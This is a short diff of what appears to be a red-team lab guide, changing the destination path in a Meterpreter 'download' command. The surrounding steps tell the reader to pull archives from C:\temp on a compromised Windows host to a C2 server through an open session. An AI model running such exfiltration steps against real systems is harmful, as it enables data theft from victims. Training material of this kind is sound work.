@@ -210,7 +210,7 @@ sessions -i 1
 1. Use the download command in the session to transfer each archive from C:\temp\ to your c2 server.
 ```
 # double backslashes because meterpreter interprets "\" as an escape character
-download -r C:\\temp\\archives /home/kali/Desktop/
+download -r C:\\temp\\archives /home/champuser/Desktop/
 ```
 
 2. Verify each file transferred completely to your c2.<br>
